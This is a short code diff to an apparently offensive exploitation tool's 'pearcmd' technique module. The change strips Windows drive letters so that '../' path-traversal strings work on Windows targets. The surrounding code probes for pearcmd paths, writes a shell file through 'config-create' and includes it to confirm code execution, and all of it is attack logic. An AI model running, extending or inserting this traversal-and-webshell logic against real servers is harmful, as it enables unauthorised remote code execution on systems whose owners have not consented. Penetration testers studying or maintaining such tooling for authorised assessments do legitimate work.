@@ -3,9 +3,13 @@
 #
 # This file is licensed under GPLv2. See LICENSE.txt for details.
 
+import re
+
 from lib.techniques.base import BaseTechnique, Finding, combine_injection
 from lib.logger import random_string
 from lib.tamper import apply_tampers
+
+_DRIVE_RE = re.compile(r'^[A-Za-z]:[\\/]')
 
 
 class PearcmdTechnique(BaseTechnique):
@@ -183,14 +187,15 @@ class PearcmdTechnique(BaseTechnique):
         """
         paths = self._get_pearcmd_paths()
         move = self.config.move
-        start_depth = self.config.found_move
+        start_depth = 0 if self.config.found_absolute else self.config.found_move
 
         ext = self.config.suffix_ext
 
         for depth in range(start_depth, move + 1):
             for path in paths:
                 if depth:
-                    probe_path = '../' * depth + path.lstrip('/')
+                    rel = _DRIVE_RE.sub('', path).lstrip('/')
+                    probe_path = '../' * depth + rel
                 else:
                     probe_path = path
                 if ext and probe_path.endswith(ext):
@@ -302,8 +307,11 @@ class PearcmdTechnique(BaseTechnique):
                     f"config-create reported success for {shell_path}")
 
             # Verify by including the written file
-            include_path = (traversal + shell_path.lstrip('/')
-                            if traversal else shell_path)
+            if traversal:
+                rel = _DRIVE_RE.sub('', shell_path).lstrip('/')
+                include_path = traversal + rel
+            else:
+                include_path = shell_path
             if ext and include_path.endswith(ext):
                 include_path = include_path[:-len(ext)]
             resp2, _ = self._inject_payload(
@@ -417,8 +425,11 @@ class PearcmdTechnique(BaseTechnique):
 
         for base in self.INSTALL_DOWNLOAD_BASES:
             abs_path = f'{base}/{shell_name}'
-            include_path = (traversal + abs_path.lstrip('/')
-                            if traversal else abs_path)
+            if traversal:
+                rel = _DRIVE_RE.sub('', abs_path).lstrip('/')
+                include_path = traversal + rel
+            else:
+                include_path = abs_path
             if ext and include_path.endswith(ext):
                 include_path = include_path[:-len(ext)]
             self.logger.debug(
